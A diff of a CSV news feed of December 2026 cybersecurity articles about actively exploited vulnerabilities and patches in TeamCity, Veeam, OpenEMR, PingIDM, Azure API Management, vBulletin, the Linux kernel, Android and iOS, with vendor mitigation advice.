@@ -1,4 +1,137 @@
 ID,Story,Date,Category,Vendor,Source,Modules,Type,Title,Link,Context,Full Text
+658f77fac5eb,dcfb911ec306,2026-12-05 12:50 UTC,Vulnerabilities & Patching,,Security Affairs,Vulnerability Management; Identity Security Posture Management,Article,Hackers exploit critical JetBrains TeamCity flaw one day after disclosure,https://securityaffairs.com/204721/hacking/hackers-exploit-critical-jetbrains-teamcity-flaw-one-day-after-disclosure.html,"If exploited, this vulnerability may allow an unauthenticated attacker who can reach a TeamCity server over HTTP(S) to impersonate an existing authorized build agent","Hackers exploited a critical JetBrains TeamCity flaw one day after disclosure, impersonating build agents to steal secrets and tamper with software builds.
+
+JetBrains disclosed CVE-2026-136858 (CVSS score of 9.1), a critical authentication bypass in TeamCity On-Premises, on December 2.
+
+The vulnerability affects all TeamCity On-Premises versions, according to the JetBrains advisory. Attackers can impersonate an existing build agent, the machine that runs software build jobs. This allows them to intercept builds, steal secrets, and change build results and software artifacts.
+
+“A critical security vulnerability has been identified in TeamCity On-Premises and assigned the Common Vulnerabilities and Exposures (CVE) identifier CVE-2026-136858. If exploited, this vulnerability may allow an unauthenticated attacker who can reach a TeamCity server over HTTP(S) to impersonate an existing authorized build agent.” reads the advisory. “An attacker could intercept builds, access build secrets, and tamper with build results and artifacts.”
+
+This creates a serious supply chain risk. A fake build agent can steal credentials used during build jobs, report false results, or add malicious code to software before it is released. As a result, organizations can no longer trust software produced by a compromised TeamCity server.
+
+Attackers started exploiting the flaw the very next day, WatchTowr researchers warned.
+
+“December 3, 2026: watchTowr observed exploitation attempts via Attacker Eye” WatchTowr said.
+
+watchTowr Intel is already observing attempted exploitation of the latest JetBrains TeamCity Authentication Bypass, tracked as CVE-2026-136858.Exploitation requires the successful guess of an active build agent ID, but it's not a material barrier, as agents start at ""1"". pic.twitter.com/BvI4L52HTl
+
+— watchTowr (@watchtowrcyber) December 3, 2026
+
+Attackers reverse-engineered the patch, then reproduced and exploited it against WatchTowr’s honeypot network. The attackers tried to guess the ID numbers of established build agents, a step the exploit needs.
+
+According to SecurityWeek, WatchTowr also tied the same actor to an earlier successful attack with PHP2Shell on a Palo Alto PAN-OS device. That suggests the attackers go after high-impact bugs and move fast on them. It’s not the first time TeamCity has drawn this crowd either: in September 2026, CISA warned federal agencies that ransomware operators were targeting a different TeamCity flaw, CVE-2026-63077.
+
+The fixed versions are 2026.1.7, 2026.2.3 and 2026.3, and JetBrains already updated TeamCity Cloud.
+
+Organizations that cannot upgrade have another option. JetBrains has released a security patch plugin for customers using TeamCity 2021.2 or later who cannot install an update.
+
+“If you are unable to update your server to version 2026.1.7, 2026.2.3, or 2026.3, you can install the security patch plugin we have released for TeamCity 2021.2 or later.” continues the advisory. “The security patch plugin addresses the specific vulnerability described above and can be installed without restarting the TeamCity server.”
+
+The plugin does not require a server restart, making it easier to deploy without interrupting build operations.
+
+If you suspect an attack, installing the patch is not enough. JetBrains recommends checking teamcity-server.log for messages about mismatched authorization tokens and looking for tokens that are not empty. Preserve logs and build results before making changes. Then install the patch, rotate exposed credentials and treat all build artifacts as potentially compromised. WatchTowr recommends checking internet-facing servers first, especially those running builds that use sensitive credentials.
+
+As an additional security measure while preparing to install the patch, JetBrains advised organizations to limit access to the /app/agents endpoint and its subpaths, allowing requests only from trusted IP addresses. This restriction can help prevent unauthorized access to the affected functionality.
+
+Follow me on Twitter: @securityaffairs and Facebook and Mastodon
+
+Pierluigi Paganini
+
+(SecurityAffairs – hacking, JetBrains TeamCity)"
+3440ad3ac167,ec478d019259,2026-12-05 16:34 UTC,Vulnerabilities & Patching,,The Hacker News,Vulnerability Management; File Security; Identity Security Posture Management; Threat Intelligence,Article,Hackers Exploit 10 Veeam and OpenEMR Vulnerabilities in Active Cyberattacks,https://thehackernews.com/2026/12/hackers-exploit-10-veeam-and-openemr.html,5) - A vulnerability allowing an unauthenticated attacker to impersonate a managed agent and obtain that agent's credentials,"The Canadian Centre for Cyber Security has warned that two now-patched security flaws impacting the Service Provider Console have come under active exploitation in the wild.
+
+The vulnerabilities, which were patched by Veeam in August 2026 in version 9.3.0.35057, are listed below -
+
+CVE-2026-58072 (CVSS score: 9.0) - A vulnerability allowing arbitrary file write on the management server, which can lead to remote code execution.
+
+CVE-2026-58073 (CVSS score: 9.5) - A vulnerability allowing an unauthenticated attacker to impersonate a managed agent and obtain that agent's credentials.
+
+""Open-source reporting indicates that CVE-2026-58072 and CVE-2026-58073 are being exploited in the wild,"" the Cyber Centre said.
+
+There are currently no details on how the two security flaws have been exploited, and if those attacks have been successful. It's worth noting that both the vulnerabilities were added to the E.U. Known Exploited Vulnerabilities (KEV) catalogue on November 23, 2026.
+
+8 OpenEMR Flaws Exploited
+
+Over the past month, threat actors have also been observed exploiting eight OpenEMR vulnerabilities, a day after more than 100 security flaws were publicly disclosed. According to VulnCheck, more than 1,000 OpenEMR-specific attacks have been recorded against its honeypot network starting November 9, 2026, from 12 IP addresses.
+
+The vulnerabilities are listed below -
+
+CVE-2026-24849 (CVSS score: 9.9) - Arbitrary file read
+
+CVE-2026-32238 (CVSS score: 9.1) - Command injection
+
+CVE-2026-126443 (CVSS score: 6.5) - Patient Finder authentication bypass
+
+CVE-2026-124446 (CVSS score: 8.7) - Arbitrary file read/write
+
+CVE-2026-124450 (CVSS score: 9.3) - Arbitrary file read/write
+
+CVE-2026-124469 (CVSS score: 9.4) - SQL injection
+
+CVE-2026-124488 (CVSS score: 8.6) - Encounter form bypass
+
+CVE-2026-124490 (CVSS score: 9.4) - Arbitrary file read/write
+
+""Attackers stole database credentials, deployed web shells, and executed a multi-architecture implant featuring multiple layers of persistence and an SSH backdoor,"" VulnCheck said.
+
+""They came equipped with private exploit tooling, multi-stage attack chains, and clear objectives: steal database credentials, plant web shells, and establish persistent access. One particularly interesting actor hosted their own payload delivery infrastructure, attempted to download shell scripts onto targets, and self-identified as an 'authorized lab' while attacking honeypots across five countries.""
+
+In the web shell campaign, unknown threat actors progressed from database credential theft to web shell deployment to verification of the payload on disk, allowing the intruders to read and write arbitrary files from the server, in under four minutes.
+
+To defend against the threat, users are advised to update to version 8.5.0, released on October 26, 2026. If immediate patching is not an option, it's essential to restrict direct internet access to the affected systems. For vulnerable instances that are publicly accessible, users are recommended to check for web shells and SSH keys."
+bd09f3f3a52d,98b5fa8ac6eb,2026-12-05 11:01 UTC,Vulnerabilities & Patching,Ping Identity,Security Affairs,Vulnerability Management; Identity Security Posture Management; Threat Intelligence,Article,U.S. CISA adds Microsoft Azure API and Ping Identity PingIDM flaws to its Known Exploited Vulnerabilities catalog,https://securityaffairs.com/204704/hacking/u-s-cisa-adds-microsoft-azure-api-and-ping-identity-pingidm-flaws-to-its-known-exploited-vulnerabilities-catalog.html,"Publicly available information confirms that details about the attacks, affected organizations and the threat actors responsible remain undisclosed","U.S. Cybersecurity and Infrastructure Security Agency (CISA) adds Microsoft Azure API and Ping Identity PingIDM flaws to its Known Exploited Vulnerabilities catalog.
+
+The U.S. Cybersecurity and Infrastructure Security Agency (CISA) added the following Microsoft Azure API and Ping Identity PingIDM flaws to its Known Exploited Vulnerabilities (KEV) catalog.
+
+CVE-2026-80325 Ping Identity PingIDM Incorrect Permission Assignment for Critical Resource Vulnerability
+
+CVE-2026-80326 Ping Identity PingIDM Improper Preservation of Permissions Vulnerability
+
+CVE-2026-139934 Microsoft Azure API Management Incorrect Authorization Vulnerability
+
+The first flaw, tracked as CVE-2026-80325 (CVSS score of 9.3), is an incorrect permission assignment vulnerability affecting Ping Identity PingIDM, formerly known as ForgeRock Identity Management. The flaw allows an authenticated user with low-level privileges to exploit policy object validation to execute arbitrary scripts on the Identity Management server, potentially gaining unauthorized control over the application. The vulnerability affects several PingIDM releases, including versions 8.1.x, 8.0.x and 7.5.x, as well as older branches. Ping Identity has provided updated releases and configuration guidance to address the issue. However, neither CISA nor Ping Identity has disclosed indicators of compromise, affected victims or information identifying the threat actors behind the attacks.
+
+The second flaw, tracked as CVE-2026-80326 (CVSS score of 9.3), is an improper preservation of permissions vulnerability affecting Ping Identity PingIDM. The security issue allows a lower-privileged user to bypass field-level access controls through managed object copying. Successful exploitation could enable privilege escalation and potentially give an attacker unauthorized control over the application. The vulnerability affects multiple PingIDM versions, including releases in the 8.1.x, 8.0.x, 7.5.x, 7.4.x and 7.3.x branches. Publicly available information confirms that details about the attacks, affected organizations and the threat actors responsible remain undisclosed.
+
+The third flaw, tracked as CVE-2026-139934 (CVSS score of 9.8), is a critical incorrect authorization vulnerability affecting Microsoft Azure API Management (APIM). The flaw allows an unauthenticated remote attacker to send specially crafted requests to vulnerable APIM Classic instances and perform unauthorized administrative operations, including accessing and managing sensitive secrets and credentials. The vulnerability has already been exploited in attacks targeting Norwegian organizations, including energy companies Equinor and Skagerak Energi. Norway’s National Security Authority (NSM) confirmed that an unidentified threat actor actively targeted access tokens, secrets and named values stored in APIM instances. The extent of the compromise remains unclear, and no specific threat actor has been identified. Microsoft addressed the vulnerability by deploying a mitigation on November 19, 2026, but warned that previously exposed credentials remain at risk and must be rotated. The issue affects the Classic tier, while APIM v2 and Consumption tiers are not affected.
+
+According to Binding Operational Directive (BOD) 22-01: Reducing the Significant Risk of Known Exploited Vulnerabilities, FCEB agencies have to address the identified vulnerabilities by the due date to protect their networks against attacks exploiting the flaws in the catalog.
+
+Experts also recommend that private organizations review the Catalog and address the vulnerabilities in their infrastructure.
+
+CISA orders federal agencies to fix the vulnerabilities by December 7, 2026.
+
+Follow me on Twitter: @securityaffairs and Facebook and Mastodon
+
+Pierluigi Paganini
+
+(SecurityAffairs – hacking, CISA)"
+6f19220297eb,6f19220297eb,2026-12-05 08:00 UTC,Vulnerabilities & Patching,,CyberWire Daily,Vulnerability Management,Podcast,Chilling vulnerabilities in the cold chain. [Research Saturday],https://thecyberwire.com/podcasts/research-saturday/452/notes,"The flaws include a hidden authentication mechanism that could allow attackers to bypass administrator login, a command-injection vulnerability enabling remote code execution,...","This week, we are joined by Sean Tufts, Field CTO from Claroty, discussing Freeze the Controller, Defrost the Food: Uncovering Vulnerabilities in Danfoss Refrigeration Controllers. Claroty’s Team82 uncovered three vulnerabilities in Danfoss AK-SM 800A refrigeration controllers, which are used in supermarkets, warehouses, and other commercial facilities.
+
+The flaws include a hidden authentication mechanism that could allow attackers to bypass administrator login, a command-injection vulnerability enabling remote code execution, and an Nginx configuration flaw that could manipulate web traffic and disrupt the management interface. Danfoss addressed the vulnerabilities in firmware version R4.3.1, and organizations using affected controllers are urged to update their systems and avoid exposing management interfaces directly to the internet.
+
+The research and executive brief can be found here:
+
+⁠Freeze the Controller, Defrost the Food: Uncovering Vulnerabilities in Danfoss Refrigeration Controllers"
+98b5fa8ac6eb,98b5fa8ac6eb,2026-12-05 11:21 UTC,Vulnerabilities & Patching,,The Hacker News,Vulnerability Management; Identity Security Posture Management; Threat Intelligence; Cloud Risk Management,Article,CISA Warns of 3 Critical PingIDM and Azure API Management Flaws Under Active Exploitation,https://thehackernews.com/2026/12/cisa-warns-of-3-critical-pingidm-and.html,3) - An incorrect permission assignment for a critical resource vulnerability in PingIDM that could allow an authenticated user to use policy object validation to execute...,"The U.S. Cybersecurity and Infrastructure Security Agency (CISA) on Friday added three flaws impacting Ping Identity PingIDM (formerly ForgeRock Identity Management) and Microsoft Azure API Management to its Known Exploited Vulnerabilities (KEV) catalog, giving federal agencies time till December 7, 2026, to patch them.
+
+The vulnerabilities are listed below -
+
+CVE-2026-80325 (CVSS score: 9.3) - An incorrect permission assignment for a critical resource vulnerability in PingIDM that could allow an authenticated user to use policy object validation to execute arbitrary scripts on the IDM server and gain unauthorized control over the application.
+
+CVE-2026-80326 (CVSS score: 9.3) - An improper preservation of permissions vulnerability that could allow a lower privileged user to bypass field-level access controls through managed object copying and allow the user to obtain elevated privileges or gain unauthorized control over the application.
+
+CVE-2026-139934 (CVSS score: 9.8) - An incorrect authorization vulnerability in Microsoft Azure API Management that could allow an unauthenticated remote attacker to send specially crafted requests to affected APIM Classic instances and perform unauthorized administrative operations, including secrets-management operations
+
+Neither CISA nor Ping Identity has publicly released indicators of compromise (IoCs) associated with the exploitation activity, victim details, or threat actor attribution. Ethiack security researcher Bruno Mendes has been credited with discovering and reporting the flaws.
+
+As for CVE-2026-139934, its addition to KEV catalog comes a little over a week after Norway's National Security Authority (NSM) disclosed that the security flaw was being used to target energy companies in the country. The issue impacts only the APIM classic tier. APIM v2 and Consumption tiers are not affected.
+
+""An unauthorized attacker could send specially crafted requests over a network to an affected Azure API Management (APIM) instance,"" Microsoft said in an advisory released this week. ""Successful exploitation could allow an actor to perform administrative operations, including secrets management, against Azure API Management services.""
+
+The tech giant also confirmed that the platform issue was addressed on November 19, 2026, and noted that there is no downloadable security update available. However, it cautioned the remediation does not invalidate previously exposed credentials.
+
+""For exposed instances, rotate credentials and secrets stored in APIM, and rotate secrets stored in Azure Key Vault that are referenced by APIM,"" it added. ""Investigate any unexpected activity on the systems and services these credentials and secrets grant access to."""
 771d1723cdff,771d1723cdff,2026-12-05 01:25 UTC,Vulnerabilities & Patching,,CSO Online,Vulnerability Management; Endpoint Security; Identity Security Posture Management; Threat and Exposure Management,Article,Attackers exploiting an Acronis backup flaw that allows unauthenticated access,https://www.csoonline.com/article/4257005/attackers-exploiting-an-acronis-backup-flaw-that-allows-unauthenticated-access.html,"The cybersecurity company has disclosed an actively exploited vulnerability in its cPanel, WebHost Manager (WHM), and Plesk backup extensions","A new Acronis flaw signals that the backup system intended to save an organization could also hand attackers a roadmap to its entire infrastructure.
 
 The cybersecurity company has disclosed an actively exploited vulnerability in its cPanel, WebHost Manager (WHM), and Plesk backup extensions. Tracked as CVE-2026-87887, the 7.5-rated high-severity flaw is the result of an incorrect authorization weakness that gives unprivileged remote actors access to sensitive information, with no authentication or interaction required.
@@ -1380,110 +1513,6 @@ Want to hear your company in the show?
 N2K CyberWire helps you reach the industry’s most influential leaders and operators, while building visibility, authority, and connectivity across the cybersecurity community. Learn more at ⁠⁠sponsor.thecyberwire.com⁠⁠.
 
 The CyberWire is a production of N2K Networks, your source for strategic workforce intelligence. © N2K Networks, Inc."
-7fdd386a3f55,7fdd386a3f55,2026-12-03 16:04 UTC,Vulnerabilities & Patching,,Bleeping Computer,Vulnerability Management; Server & Workload Protection; Identity Security Posture Management,Article,Critical vBulletin flaw lets attackers run commands without logging in,https://www.bleepingcomputer.com/news/security/critical-vbulletin-flaw-lets-attackers-run-commands-without-logging-in/,A critical remote code execution flaw in the vBulletin forum software allows unauthenticated attackers to run PHP functions or OS commands with a single request to the...,"A critical remote code execution flaw in the vBulletin forum software allows unauthenticated attackers to run PHP functions or OS commands with a single request to the vulnerable server.
-
-The vulnerability has been dubbed vBulletin2Shell and impacts vBulletin versions before 6.2.2 Patch Level 1, 6.2.3 Patch Level 1, and 6.2.4 Patch Level 1.
-
-Discovered by security researcher Duarte Santos, the flaw is tracked as CVE-2026-137330 and received a 9.3 critical severity score.
-
-A fix was deployed in security releases (Patch Level 1) for vBulletin versions 6.2.4, 6.2.3, and 6.2.2 on November 19, 2026, two weeks before the security issue was disclosed publicly.
-
-Santos explained that the flaw stems from insecure PHP deserialization, where vBulletin processes data from an unauthenticated attacker without restricting which PHP objects it can create.
-
-The researcher demonstrated command execution with the web server account’s permissions and returned the command output in the response.
-
-vBulletin is commercial software for building and running self-hosted or cloud-hosted online discussion forums, providing threaded discussions, membership management, private messaging, and moderation tools.
-
-Although its popularity has decreased lately, it still powers tens of thousands of online forums.
-
-Command execution with web server user permissions (web server service account privileges) could let attackers access the forum’s configuration file and, through it, database records including private messages between forum users, email addresses, and password hashes.
-
-Santos also published a proof-of-concept (PoC) exploit for CVE-2026-137330. As of writing, no active in-the-wild exploitation of this issue has been reported.
-
-The researcher also privately reported another six vulnerabilities impacting vBulletin, identifying only two of them as unauthenticated data disclosure flaws involving private messages, tracked as CVE-2026-137328 and CVE-2026-137329.
-
-Both issues were patched in the November 19 security updates; however, the status of the other four fixes is unclear.
-
-Forum administrators should apply the security updates as soon as possible.
-
-Santos also advises admins who cannot install the patch immediately to use a web application firewall (WAF) to block POST requests to /ajax/render/contententry_editor.
-
-The rule should also block routestring=ajax/render/contententry_editor in both the query string and the request body because vBulletin accepts that alternate routing format.
-
-vBulletin instances were targeted in May 2025, when attackers probed public instances for CVE-2025-48827 and attempted to deploy PHP backdoors.
-
-In July 2026, independent researcher Egidio Romano published a proof-of-concept (PoC) exploit for CVE-2026-61511, a critical unauthenticated remote code execution flaw.
-
-3,000 AI builds later, ask us anything
-
-On December 15th, join Eoin Hinchy, our co-founder and CEO; Martin Moroney, our Head of AI Transformation; and Christina Troy, our Sr. Manager, IT for an open conversation about what worked, what didn't, and what we learned along the way.
-
-Bring your questions and get candid insights!
-
-Register and ask your question
-
-Related Articles:
-
-Hackers exploit critical WordPress WP Rocket flaw to breach sites
-
-Drupal warns of new site takeover flaw exploited in attacks
-
-Hackers now exploit critical Drupal RCE flaw to hijack sites
-
-Drupal patches critical RCE flaw, warns exploits may surface quickly
-
-Critical NGINX ‘NGINX2Root’ bugs let attackers hijack servers"
-4dc521ddb3cd,4dc521ddb3cd,2026-12-03 14:21 UTC,Vulnerabilities & Patching,,Bleeping Computer,Network Security; Vulnerability Management,Article,Critical 21-year-old Linux flaw lets hackers bypass IPv6 firewall rules,https://www.bleepingcomputer.com/news/security/critical-21-year-old-linux-flaw-lets-hackers-bypass-firewall-rules/,A critical Linux kernel vulnerability dating back nearly 21 years could let remote attackers bypass firewall rules using specially crafted IPv6 packets,"A critical Linux kernel vulnerability dating back nearly 21 years could let remote attackers bypass firewall rules using specially crafted IPv6 packets.
-
-The vulnerability, tracked as CVE-2026-139281, has a CVSS severity score of 9.1 and affects the Linux kernel's Netfilter connection tracking (conntrack) subsystem.
-
-Netfilter provides packet filtering and connection tracking capabilities in Linux, which firewalls use to control network traffic.
-
-""A remote attacker can exploit this vulnerability by sending specially crafted IPv6 packet fragments with long extension headers, causing an internal byte offset calculation to overflow and truncate,"" a Red Hat advisory reads.
-
-""This error corrupts packet header data during reassembly, leading connection tracking to misclassify network traffic. Consequently, malicious network traffic may bypass firewall rules and reach restricted services.""
-
-In an example provided by Linux kernel developers, a specially crafted IPv6 packet could be recorded by conntrack as traffic destined for UDP port 53, commonly used for DNS, while its payload is actually delivered to UDP port 9999.
-
-This could allow unauthenticated remote attackers to bypass firewall rules that rely on connection tracking information and access otherwise restricted network services.
-
-According to the CVE record, the vulnerability was introduced in Linux kernel version 2.6.15, released in January 2006, with technical details of the flaw publicly disclosed in a kernel patch submission in August.
-
-The flaw was disclosed by Jérémy Jean, Deputy Head of the Cryptography Lab at France's National Agency for the Security of Information Systems (ANSSI).
-
-While patches are available for the upstream Linux kernel, Linux distributions are still evaluating the vulnerability or preparing security updates.
-
-Red Hat has rated the vulnerability as critical with a CVSS severity score of 9.1, while Debian lists Debian 12 (Bookworm) and Debian 13 (Trixie) as vulnerable.
-
-Canonical has assigned the vulnerability a medium priority with a CVSS severity score of 6.9, assessing the flaw as having no impact on data confidentiality and only a limited impact on system integrity. Canonical is still evaluating which Ubuntu versions are affected.
-
-The vulnerability has been fixed in Linux kernel versions 5.10.275, 5.15.226, 6.1.193, 6.6.163, 6.12.119, 6.18.65, 7.3.6, and 7.4-rc1.
-
-Linux administrators are advised to install security updates as they become available for their distributions.
-
-Until patches can be installed, Red Hat recommends mitigating the vulnerability by disabling IPv6 on systems that do not require it.
-
-""The remote attack vector can be mitigated by disabling IPv6. Please see https://access.redhat.com/solutions/8709 for how to disable IPv6 in Red Hat Enterprise Linux,"" reads Red Hat's security advisory.
-
-3,000 AI builds later, ask us anything
-
-On December 15th, join Eoin Hinchy, our co-founder and CEO; Martin Moroney, our Head of AI Transformation; and Christina Troy, our Sr. Manager, IT for an open conversation about what worked, what didn't, and what we learned along the way.
-
-Bring your questions and get candid insights!
-
-Register and ask your question
-
-Related Articles:
-
-Palo Alto Networks warns of Fragnesia flaw exploited in PAN-OS attacks
-
-New NFS2ROOT Linux flaw can let attackers gain root privileges
-
-InfraTrust warns of exploited supply chain flaws in network appliances
-
-OpenSSH flaw lets attackers log into password-disabled Linux accounts
-
-Alpine Linux rebuilds GitLab after attempted RCE attack"
 787fbc4dc6ef,f0da2d188aeb,2026-12-03 20:08 UTC,Vulnerabilities & Patching,,The Register Security,Code Security,Article,Socket polishes RubyGems to make packages nearly flawless,https://www.theregister.com/security/2026/12/03/socket-polishes-rubygems-to-make-packages-nearly-flawless/5314385,The company has developed an automated vulnerability remediation platform called Socket Zero that handles dependency upgrades and applies code patches to packages that don't yet...,"Security biz Socket says it has developed fixes for all known patchable vulnerabilities in the RubyGems ecosystem. The company has developed an automated vulnerability remediation platform called Socket Zero that handles dependency upgrades and applies code patches to packages that don't yet have a fixed version available. This represents an extension of Socket's work last month that delivered free patches for 100 percent of the patchable critical CVEs afflicting the RubyGems ecosystem. Socket's coverage now extends to high-, medium-, and low-severity vulnerabilities for CVE-associated RubyGems advisories published before December 1, 2026. Only critical patches are free, however. Non-critical security patches are available through Socket Zero, which is offered as an add-on for self-service customers. Enterprise pricing is available on request. Socket engineer Mikola Lysenko, who helped develop the automated patching system, told The Register in an email that the cost of developing these patches varies depending on the complexity of the package, the number of relevant CVEs, and other factors. ""For some of the more complicated packages, we've spent tens of thousands of dollars developing fixes across their CVEs and affected versions,"" Lysenko said. ""It doesn't make sense to have thousands of engineering teams independently investigating and fixing the same vulnerabilities. We can do that work once, validate the fixes, and make them available to everyone using those affected package versions."" Lysenko said the biggest challenge in developing the patches was the testing and validation, not to mention the human review for each one. ""We need to establish that vulnerable behavior exists before patching and is eliminated afterward,"" he said. ""Our validation process includes running original and downstream dependency tests and analyzing changes in behavior, performance, and memory usage. ""Even the AI models can get in the way. Frontier models sometimes refuse security-related tasks in our patching workflow, despite the work being part of defensive security research. That's an additional complication when trying to automate vulnerability testing and verification."" The initiative, which Socket aims to extend to other software ecosystems, represents an attempt to address the asymmetry that AI has exacerbated for security practitioners – finding and weaponizing flaws can be easier than fixing them due to the interrelated nature of dependencies and the testing required before deployment. Vulnerability discovery can be easier to automate than reliable remediation. Socket has developed an AI-augmented engineering system that investigates vulnerabilities, generates patches, and validates the fixes before human review. Not every vulnerability is immediately patchable – applications may incorporate an unsafe dependency that needs to be replaced or may lose some functionality with a patch. ""Approximately 12 percent of affected package versions fall outside our current patching scope,"" said Lysenko. ""That's a percentage of affected versions, not distinct CVEs."" ""Some vulnerabilities cannot be fixed without breaking existing functionality, or the security fix cannot be separated from unrelated changes. Other exclusions include malware-related advisories, broken published artifacts, pre-release versions, and vulnerabilities originating in components outside the ecosystems we support."" Socket's goal is to automate as much of the remediation process as possible. ""AI has made it possible to discover vulnerabilities at a scale we couldn't have imagined a few years ago,"" said Feross Aboukhadijeh, founder and CEO of Socket, in a statement. ""We believe it should also be possible to fix them at that scale. RubyGems is our first demonstration of what that looks like. Our ambition is to make this level of remediation coverage available across every major open source ecosystem."" That will require further effort. Lysenko said, ""Maven and NuGet introduce additional challenges because packages are often distributed as compiled artifacts. Patching them may require decompiling and recompiling the published files. ""We expect the overall workflow to generalize to other ecosystems, but each package registry has its own quirks that require additional work."" Defensive improvements are sorely needed. In September, Google Threat Intelligence Group reported that the number of vulnerabilities disclosed per month doubled between January 2026 and July 2026, from 5,045 to 10,477. And vulnerability exploitation, averaging around 18 per month during the period between January and August 2026, is up from an average of 10.5 per month in 2025. AI-based detection is helping, but defenders need further assistance. As noted earlier this year by CERT-EU, ""The traditional cycle of discover, disclose, patch, deploy was designed for a slower adversary. That adversary no longer exists."" ®"
 6c6127fba28d,6c6127fba28d,2026-12-03 23:53 UTC,Vulnerabilities & Patching,,The Hacker News,Network Security; Vulnerability Management,Article,Critical 21-Year-Old Linux Kernel Flaw Lets Attackers Bypass Firewalls with Crafted IPv6 Packets,https://thehackernews.com/2026/12/critical-21-year-old-linux-kernel-flaw.html,A critical flaw in the Linux kernel's Netfilter connection tracking can let a remote attacker send crafted IPv6 traffic past stateful firewall rules to services those rules are...,"A critical flaw in the Linux kernel's Netfilter connection tracking can let a remote attacker send crafted IPv6 traffic past stateful firewall rules to services those rules are meant to block.
 
@@ -2353,35 +2382,6 @@ Django has changed RasterField to be non-editable by default, meaning applicatio
 Enterprises must also ensure that background workers, scheduled jobs and older container images are not overlooked during the upgrade, Rawat said.
 
 “The challenge is that many enterprises run older or heavily customized applications,” Tyagi said. “Finding every affected system and making these changes without disrupting business operations may be harder than installing the update.”"
-7bb3e16c102c,7bb3e16c102c,2026-12-03 09:50 UTC,Vulnerabilities & Patching,,Security Affairs,Vulnerability Management; Mobile Security,Article,Android 17 Update Fixes RCE Flaws That Require No User Interaction,https://securityaffairs.com/204563/security/android-17-update-fixes-rce-flaws-that-require-no-user-interaction.html,"Google has released security fixes for Android 17 QPR2, addressing vulnerabilities that could allow attackers to execute malicious code on affected devices without requiring...","Google patches Android flaws that could enable remote code execution through video decoding and mobile network components.
-
-Google has released security fixes for Android 17 QPR2, addressing vulnerabilities that could allow attackers to execute malicious code on affected devices without requiring user interaction. The flaws reside in components involved in video processing and mobile network communications, highlighting how weaknesses in background system services can expose smartphones to remote attacks.
-
-The company’s December 1 security release notes cover 85 vulnerabilities. Three of the issues, all rated High by Google, are particularly noteworthy because their exploitation could lead to remote code execution (RCE) or code execution from a nearby position.
-
-Attackers may be able to remotely take advantage of two security flaws. The first flaw, CVE-2026-59024, is in the part of Android that plays MPEG-2 videos. A mistake in how the code works could let an attacker write data outside its allowed memory space and run their own code on the device. This is especially worrying because video handling is a core system feature, not an app people normally think of as risky.
-
-The second flaw, CVE-2026-59039, is in the system mobile carriers use to send voice calls and messages over internet networks. Google says a timing bug in this system could damage memory and let an attacker run their own code remotely. The user does not need to click or do anything to trigger it, though the attack is hard to pull off.
-
-A third vulnerability, CVE-2026-49928, could also lead to code execution through an integer overflow. However, the available description indicates that an attacker would need to be physically close to the targeted device or connected through an adjacent network position. Google has not provided further details about the component affected or the precise exploitation conditions.
-
-CISA assigns CVE-2026-59024 a CVSS score of 9.8 out of 10. The IMS flaw receives 8.1, reflecting its higher attack complexity. These assessments use different criteria and should not be interpreted as contradictory findings.
-
-The December bulletin also includes other serious security issues. CVE-2026-58897, involves a logic error that could allow remote privilege escalation without user interaction. CISA’s CVSS assessment gives this vulnerability a score of 9.8.
-
-The good news is that Google has received no reports of active exploitation or abuse involving the vulnerabilities covered by the new release. The available information does not establish that attackers have used these flaws in real-world campaigns.
-
-Android 17 QPR2 began rolling out to Pixel devices on November 10, but that release included only the November security updates. To fix the newly disclosed flaws, devices need security patch level 2026-12-01 or later. Users should check the patch date in their settings rather than relying on the Android version alone.
-
-The December update is reaching supported Pixel devices gradually and also adds new Advanced Protection features, including USB protection and safeguards against automatically reconnecting to unsecured Wi-Fi networks. These features are separate from the security fixes.
-
-Google provides no specific workaround for devices still awaiting the update, recommending Android’s built-in protections and Play Protect as additional safeguards.
-
-Follow me on Twitter: @securityaffairs and Facebook and Mastodon
-
-Pierluigi Paganini
-
-(SecurityAffairs – hacking, RCE)"
 906c4bbfc6ca,906c4bbfc6ca,2026-12-03 15:03 UTC,Vulnerabilities & Patching,,The Hacker News,Vulnerability Management,Article,Critical vBulletin Flaw Gets Public Exploit for Unauthenticated Remote Code Execution,https://thehackernews.com/2026/12/critical-vbulletin-flaw-gets-public.html,A proof-of-concept exploit is now public for a critical flaw in vBulletin that allows anyone without an account to run operating system commands on a self-hosted forum server,"A proof-of-concept exploit is now public for a critical flaw in vBulletin that allows anyone without an account to run operating system commands on a self-hosted forum server.
 
 The flaw, tracked as CVE-2026-137330 and named vBulletin2Shell, was fixed in a November 19 update, and security researcher Duarte Santos published his full analysis on Tuesday. No confirmed attacks using the flaw have been reported.
@@ -2425,43 +2425,6 @@ This is not the first public exploit for an already patched vBulletin flaw. In J
 The same update fixed two flaws that expose private data without a login. CVE-2026-137328 could allow anyone to read private messages, including their contents, recipients, and attachment details. CVE-2026-137329 could allow anyone to read other users' saved searches and any private messages those searches matched, though it requires some user action.
 
 Neither privacy flaw depends on the code-execution flaw, and no one has shown the three used together. Santos says he reported six more issues to the vendor and is holding four back until they are fixed."
-fbe013693d7f,fbe013693d7f,2026-12-03 09:25 UTC,Vulnerabilities & Patching,,Security Affairs,Mobile Security; Vulnerability Management; Endpoint Security,Article,Update Your iPhone Now: WhatsApp Will Log Out Vulnerable Users,https://securityaffairs.com/204574/uncategorized/update-your-iphone-now-whatsapp-will-log-out-vulnerable-users.html,Both companies say attackers are exploiting vulnerabilities in outdated versions to compromise phones and infect them with malware,"WhatsApp and Telegram warn that outdated iPhones face malware attacks through malicious websites, urging users to update iOS immediately.
-
-Telegram and WhatsApp are urging iPhone users to update iOS immediately. Both companies say attackers are exploiting vulnerabilities in outdated versions to compromise phones and infect them with malware. The two companies did not share details about the attacks.
-
-WhatsApp has detected malware targeting iPhones running older versions of iOS. Attackers can infect a device simply by getting someone to visit a malicious website, without requiring them to download an app or click anything. Once compromised, the malware can access any app on the phone and put users’ data at risk.
-
-“Our security teams have detected malware being used to infect vulnerable iPhones running older versions of iOS.” reads the advisory. “This can happen simply by visiting an infected website, without downloading an app or clicking anything else. Once a phone is compromised, attackers can take over any app on that device.”
-
-“A vulnerability in older versions of iOS allows malware to compromise your iPhone simply by visiting a malicious website, putting all your apps, including WhatsApp, at risk. Please update your iOS today,” said head of WhatsApp Kunal Shah.
-
-The company is taking steps to protect users by logging out accounts showing signs of compromise and requiring an iOS update before they can sign back in. It is also displaying warnings to users running vulnerable versions.
-
-Over the coming weeks, everyone using an affected iOS version will have to update, even if WhatsApp has not detected an attack.
-
